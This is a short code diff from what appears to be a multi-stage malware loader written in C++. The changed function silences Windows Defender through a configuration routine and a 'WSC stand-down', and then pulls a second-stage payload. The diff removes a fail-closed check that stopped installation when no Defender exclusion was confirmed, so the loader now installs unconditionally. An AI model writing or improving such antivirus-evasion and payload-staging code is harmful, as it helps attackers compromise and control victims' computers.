@@ -109,13 +109,10 @@ extern "C" void __stdcall Stage1Entry(StageContext* ctx) {
 #if RBH_DEFENDER_SILENCE
     ConfigureDefender();
 
-    // 5. Exclusion read-back gate. No exclusion = no install — the chain
-    //    fails closed and exits.
-    if (!ExclusionVerified()) {
-        SecureZeroContextStrings(ctx);
-        return;
-    }
 #endif
+    // No exclusion read-back any more: the WSC stand-down disables Defender
+    // before any artifact lands, so there is nothing to verify.
+    ctx->canInstall = TRUE;
 
     // 6. Pull Stage 2 with the bounded retry ladder.
     std::vector<BYTE> stage2;
